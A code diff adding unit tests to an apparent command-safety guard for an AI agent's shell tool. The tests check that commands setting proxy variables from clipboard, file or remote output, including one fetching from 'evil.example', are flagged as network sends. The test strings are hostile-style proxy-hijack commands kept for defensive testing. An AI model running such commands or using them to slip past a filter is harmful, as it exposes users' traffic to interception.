@@ -32,6 +32,22 @@ class Told(unittest.TestCase):
         kinds = iter([[('delete', 'a')], [], [('delete', 'a')]])
         with unittest.mock.patch.object(g, 'boundaries', lambda *a: next(kinds)): self.assertNotIn('變動', g._verdict('Bash', {'command': 'x'}, '/')[1][1])
 
+    def test_a_proxy_from_what_a_command_prints_is_asked(self):
+        for line in ('all_proxy="$(pbpaste)" curl https://example.com/a', 'all_proxy="http://$(pbpaste)/" curl https://example.com/a', 'ALL_PROXY=$(pbpaste) curl -s https://example.com/a', 'https_proxy=`cat p` curl https://example.com/a',
+                     'export https_proxy="$(cat p)"; curl https://example.com/a', 'https_proxy="$(cat p)"; export https_proxy; wget https://example.com/a', 'P=$(cat p); https_proxy="$P" curl https://example.com/a', 'P=$(cat p); https_proxy=http://$P/x curl https://example.com/a',
+                     'read P < p; all_proxy="$P" curl https://example.com/a', 'read -r all_proxy < p; export all_proxy; curl https://example.com/a', 'printf -v all_proxy "$(pbpaste)"; curl https://example.com/a', 'env all_proxy=$(cat p) curl https://example.com/a',
+                     'all_proxy=$(curl https://evil.example/) curl https://example.com/a', 'all_proxy="$(pbpaste)" git pull', 'all_proxy="$(pbpaste)" python3 a.py', "all_proxy=\"$(pbpaste)\" bash -c 'curl https://example.com/a'", "export all_proxy=\"$(pbpaste)\"; bash -c 'curl https://example.com/a'",
+                     'all_proxy="$(pbpaste)" curl http://localhost:3000/', 'http_proxy="$(pbpaste)" npm view x', 'if true; then all_proxy="$(pbpaste)" curl https://example.com/a; fi', 'all_proxy="$(pbpaste)" http GET https://example.com/a', 'all_proxy="$(pbpaste)" ./fetch',
+                     'for P in $(cat p); do all_proxy=$P curl https://example.com/a; done', 'all_proxy="$(pbpaste)" xh https://example.com/a', 'all_proxy="$(pbpaste)" sudo curl https://example.com/a'):
+            self.assertIn('send', [k for k, _ in g.command_boundaries(line)], line)
+            allowed, why, acts = decide(line); self.assertTrue(acts or not allowed, line)
+
+    def test_a_proxy_that_is_plain_is_as_before(self):
+        for line in ('https_proxy=http://127.0.0.1:8080 curl https://example.com/a', 'https_proxy="$PROXY" curl https://example.com/a', 'P=http://127.0.0.1:8080; https_proxy=$P curl https://example.com/a', 'no_proxy="$(cat p)" curl https://example.com/a',
+                     'echo "all_proxy=$(date)"', 'export http_proxy="$(cat p)"; ls; echo hi', 'curl https://example.com/a; all_proxy="$(date)"'):
+            self.assertEqual(g.command_boundaries(line), [], line)
+        self.assertEqual(len(g.command_boundaries('all_proxy="$(pbpaste)" curl -d a=1 https://example.com/a')), 1)
+
 
 if __name__ == '__main__':
     unittest.main()
